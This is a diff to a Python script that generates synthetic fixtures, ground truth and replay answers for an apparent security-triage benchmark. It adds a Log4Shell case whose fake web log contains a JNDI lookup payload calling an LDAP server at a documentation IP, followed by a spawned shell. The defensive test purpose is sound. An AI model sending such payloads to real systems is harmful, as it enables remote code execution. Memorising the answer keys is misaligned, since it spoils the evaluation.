@@ -1,6 +1,6 @@
 """Generate the synthetic fixtures, their ground truth and the replay cache.
 
-Everything here is invented: hostnames, IPs (documentation ranges), CVE ids (CVE-2099-*),
+Everything here is invented (one exception: f21 names the real CVE-2021-44228): hostnames, IPs (documentation ranges), CVE ids (CVE-2099-*),
 advisories (reserved .invalid domain). No real organisation, system or vulnerability is depicted.
 
 IMPORTANT: the replay-cache `triage` and `tavily` entries are HAND-WRITTEN PLACEHOLDERS derived
@@ -33,7 +33,7 @@ def nb(x0, y0, x1, y1, w, h):
     return [round(x0 / w, 4), round(y0 / h, 4), round((x1 - x0) / w, 4), round((y1 - y0) / h, 4)]
 
 
-def dashboard(path: Path, title: str, host: str, rows: list[str], hot_row: int, spike: tuple[int, int], extra: list[str] | None = None):
+def dashboard(path: Path, title: str, host: str, rows: list[str], hot_row: int, spike: tuple[int, int], extra: list[str] | None = None, status: list[str] | None = None):
     W, H = 1000, 560
     img = Image.new("RGB", (W, H), BG)
     d = ImageDraw.Draw(img)
@@ -52,7 +52,7 @@ def dashboard(path: Path, title: str, host: str, rows: list[str], hot_row: int, 
     d.line(pts, fill=(34, 195, 230), width=3)
     d.text((spike[0], 96), "spike", fill=(232, 178, 58), font=F(14))
     d.rectangle([670, 90, 960, 330], outline=MUTE)
-    side = ["Gateway status", "state: DEGRADED", "uptime: 41d", "fw: 2.4.0"] + (extra or [])
+    side = (status or ["Gateway status", "state: DEGRADED", "uptime: 41d", "fw: 2.4.0"]) + (extra or [])
     for i, t in enumerate(side):
         d.text((684, 102 + i * 24), t, fill=INK, font=F(16))
     d.text((40, 345), "Recent alerts", fill=MUTE, font=F(15))
@@ -142,6 +142,39 @@ def write_case(case_id, title, category, files: dict[str, bytes | str], truth: d
     }
     (REPLAY / f"{case_id}.json").write_text(json.dumps(entry, indent=2) + "\n")
     return {"id": case_id, "title": title, "category": category}
+
+
+def build_f21() -> dict:
+    """The one case that names a REAL public vulnerability (Log4Shell, CVE-2021-44228), so a live
+    run can find a real source. Hosts, IPs and events are still invented."""
+    cid, cve = "f21-log4shell", "CVE-2021-44228"
+    (CASES / cid).mkdir(parents=True, exist_ok=True)
+    boxes = dashboard(CASES / cid / "dashboard.png", "WEB PORTAL MONITOR", "web-portal-01",
+                      ["09:14:03  ALERT  web-portal-01 java outbound LDAP -> 203.0.113.61:1389",
+                       "09:14:05  ALERT  java spawned /bin/sh"], 0, (430, 560),
+                      status=["Portal status", "state: DEGRADED", "uptime: 12d", "log4j-core: 2.14.1"])
+    log = ("2027-02-03T09:14:02Z web-portal-01 access: GET /login 200 from 203.0.113.61 ua=\"${jndi:ldap://203.0.113.61:1389/a}\"\n"
+           "2027-02-03T09:14:03Z web-portal-01 java[2201]: outbound LDAP connection to 203.0.113.61:1389\n"
+           "2027-02-03T09:14:05Z web-portal-01 proc[2290]: /bin/sh spawned by java\n"
+           f"2027-02-03T09:14:30Z web-portal-01 agent[12]: inventory: log4j-core 2.14.1 ({cve})\n")
+    truth = {"valid_cves": [cve], "boxes": [boxes["spike"], boxes["row"]], "blast": [], "injection": False,
+             "category": "screenshot", "iocs": [["ip", "IP_1"], ["port", "1389"], ["process", "java"]]}
+    tri = triage_base(cid, ["screenshot", "log"],
+        [ioc("ip", "IP_1", "log:line[1]"), ioc("port", "1389", "log:line[2]"), ioc("process", "java", "log:line[3]", 0.8)],
+        [{"description": "outbound traffic spike", "bbox": boxes["spike"], "confidence": 0.85},
+         {"description": "alert row: outbound LDAP from java", "bbox": boxes["row"], "confidence": 0.85}],
+        [{"id": "h1", "summary": "JNDI lookup string followed by outbound LDAP and a shell, consistent with Log4Shell",
+          "mitre_attack": ["T1190", "T1059"], "confidence": 0.85, "cve_candidates": [cve]}],
+        {"nodes": [], "edges": [], "compromised": []}, {"assets": [], "edges": [], "isolation_plan": ""},
+        [claim("c1", "cve", f"log4j-core 2.14.1 is affected by {cve}", cve),
+         claim("c2", "fixed_version", f"{cve} is fixed in 2.15.0", "2.15.0")],
+        [action("a1", "isolate", "Isolate web-portal-01 and block egress to IP_1", []),
+         action("a2", "patch", "Upgrade log4j-core (2.15.0 or later; check the vendor advisory for the current release)", ["c1", "c2"])])
+    text = f"{cve} (synthetic replay copy, not the real advisory). Affects log4j-core 2.14.1. Fixed in 2.15.0."
+    src = [{"url": f"https://advisories.replay.invalid/{cve}", "text": text}]
+    return write_case(cid, "Log4Shell attempt against a web portal (real public CVE)", "screenshot",
+                      {"dashboard.png": (CASES / cid / "dashboard.png").read_bytes(), "web.log": log},
+                      truth, tri, {"c1": src, "c2": src})
 
 
 def build():
@@ -469,6 +502,7 @@ def build():
         claim("c3", "cve", "The same gateway is also affected by CVE-2099-1021 (privilege escalation)", "CVE-2099-1021")],
        [action("a1", "patch", "Upgrade gateway OS to 7.2.0", ["c1", "c2"]), action("a2", "patch", "Apply the fix for CVE-2099-1021", ["c3"])], tv)
 
+    manifest.append(build_f21())
     (ROOT / "manifest.json").write_text(json.dumps(manifest, indent=2) + "\n")
     print(f"generated {len(manifest)} fixtures")
 
